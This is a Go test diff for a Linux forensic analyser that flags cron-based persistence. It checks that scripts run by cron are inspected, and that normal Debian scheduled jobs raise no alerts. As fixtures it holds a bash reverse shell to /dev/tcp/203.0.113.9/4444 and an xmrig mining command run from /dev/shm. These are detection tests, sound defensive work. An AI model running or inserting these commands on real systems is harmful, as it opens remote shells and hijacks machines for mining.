@@ -1,6 +1,7 @@
 package analysis
 
 import (
+	"encoding/json"
 	"os"
 	"path/filepath"
 	"strings"
@@ -110,5 +111,78 @@ type=EXECVE msg=audit(1799582430.007:105): argc=2 a0="ls" a1="-la"
 	}
 	if r.Linux == nil || len(r.Linux.Execucoes) != 1 || r.Linux.Execucoes[0].ChaveRegr != "" {
 		t.Errorf("artefatos: %+v", r.Linux)
+	}
+}
+
+// O cron que chama um script de nome inocente: a linha não diz nada, o
+// conteúdo do script sim. E o cron que executa arquivo de pasta temporária.
+func TestRegrasCronAlvos(t *testing.T) {
+	alvo := func(caminho, conteudo string) string {
+		b, _ := json.Marshal(map[string]any{"caminho": caminho, "citado_em": []string{"/etc/cron.d/lab"}, "estado": "arquivo",
+			"mtime_utc": "2027-01-02T10:00:00Z", "sha256": strings.Repeat("a", 64), "texto": true, "conteudo": conteudo})
+		return string(b) + "\n"
+	}
+	dir := coletaFalsa(t, "cron", map[string]string{
+		"arquivos/etc/cron.d/lab": "*/5 * * * * root /usr/local/bin/atualiza.sh\n" +
+			"0 3 * * * root bash /dev/shm/.k/roda.sh >/dev/null 2>&1\n",
+		"persistencia/cron_alvos.jsonl": alvo("/usr/local/bin/atualiza.sh", "#!/bin/sh\n# bash -i >& /dev/tcp/1.2.3.4/1 (comentário não conta)\nbash -i >& /dev/tcp/203.0.113.9/4444 0>&1\n") +
+			alvo("/dev/shm/.k/roda.sh", "#!/bin/sh\n./xmrig -o stratum+tcp://pool.example:3333\n"),
+	})
+	r, err := Analisar(dir, Opcoes{}, "teste")
+	if err != nil {
+		t.Fatal(err)
+	}
+	porRegra := map[string][]Achado{}
+	for _, a := range r.Achados {
+		porRegra[a.Regra] = append(porRegra[a.Regra], a)
+	}
+	if as := porRegra["lnx.persistencia.cron_caminho"]; len(as) != 1 || !strings.Contains(as[0].Explicacao, "/dev/shm/.k/roda.sh") {
+		t.Errorf("cron_caminho: %+v", as)
+	}
+	as := porRegra["lnx.persistencia.cron_script"]
+	if len(as) != 2 {
+		t.Fatalf("cron_script: esperava 2, veio %d: %+v", len(as), as)
+	}
+	for _, a := range as {
+		if strings.HasSuffix(a.Titulo, "atualiza.sh") && (a.Severidade != Critica || len(a.Evidencias) != 1) {
+			t.Errorf("atualiza.sh: %v, %d evidência(s)", a.Severidade, len(a.Evidencias))
+		}
+	}
+	if len(porRegra["lnx.persistencia.cron"]) != 0 {
+		t.Errorf("a regra antiga não deveria disparar: as linhas do cron são inocentes")
+	}
+}
+
+// Máquina limpa: agendamentos comuns de uma instalação Debian, administração
+// rotineira e scripts que usam /tmp só como destino.
+func TestRegrasCronAlvosMaquinaLimpa(t *testing.T) {
+	alvo := func(caminho, conteudo string) string {
+		b, _ := json.Marshal(map[string]any{"caminho": caminho, "citado_em": []string{"/etc/cron.d/x"}, "estado": "arquivo", "texto": true, "conteudo": conteudo})
+		return string(b) + "\n"
+	}
+	dir := coletaFalsa(t, "limpa", map[string]string{
+		"arquivos/etc/crontab": "SHELL=/bin/sh\nPATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin\n" +
+			"17 *\t* * *\troot\tcd / && run-parts --report /etc/cron.hourly\n" +
+			"25 6\t* * *\troot\ttest -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.daily; }\n",
+		"arquivos/etc/cron.d/e2scrub_all": "30 3 * * 0 root test -e /run/systemd/system || SERVICE_MODE=1 /usr/lib/x86_64-linux-gnu/e2fsprogs/e2scrub_all_cron\n",
+		"arquivos/etc/cron.d/php":         "09,39 *     * * *     root   [ -x /usr/lib/php/sessionclean ] && if [ ! -d /run/systemd/system ]; then /usr/lib/php/sessionclean; fi\n",
+		"arquivos/etc/cron.d/equipe": "0 2 * * * root /usr/local/bin/copia.sh > /tmp/copia.log 2>&1\n" +
+			"0 4 * * * root find /tmp -type f -mtime +7 -delete\n" +
+			"*/10 * * * * root flock -n /tmp/sinc.lock /opt/app/sinc.sh\n" +
+			"0 5 * * * www-data tar czf /var/tmp/site.tgz /var/www\n",
+		"arquivos/etc/anacrontab":            "1\t5\tcron.daily\trun-parts --report /etc/cron.daily\n",
+		"arquivos/var/spool/cron/crontabs/u": "*/15 * * * * ~/bin/sincroniza.sh >> /tmp/sinc.log\n",
+		"persistencia/cron_alvos.jsonl": alvo("/usr/local/bin/copia.sh", "#!/bin/sh\nset -e\ntmp=$(mktemp -d /tmp/copia.XXXX)\npg_dump banco | gzip > \"$tmp/banco.sql.gz\"\necho \"$SENHA\" | base64 -d > \"$tmp/chave\"\nchmod 600 /tmp/copia.log\nrsync -a \"$tmp/\" copia@10.0.0.5:/copias/\nrm -rf \"$tmp\"\n") +
+			alvo("/usr/lib/php/sessionclean", "#!/bin/sh -e\n# limpa sessões antigas\nfind /var/lib/php/sessions -type f -cmin +24 -delete\necho dados | base64 -d\nuseradd -r php-fpm\n") +
+			alvo("/opt/app/sinc.sh", "#!/bin/bash\ncurl -fsS https://api.example.com/v1/itens -o /var/lib/app/itens.json\n"),
+	})
+	r, err := Analisar(dir, Opcoes{}, "teste")
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, a := range r.Achados {
+		if strings.HasPrefix(a.Regra, "lnx.persistencia.cron") {
+			t.Errorf("achado inesperado em máquina limpa: %s (%s) %v", a.Titulo, a.Regra, a.Evidencias)
+		}
 	}
 }
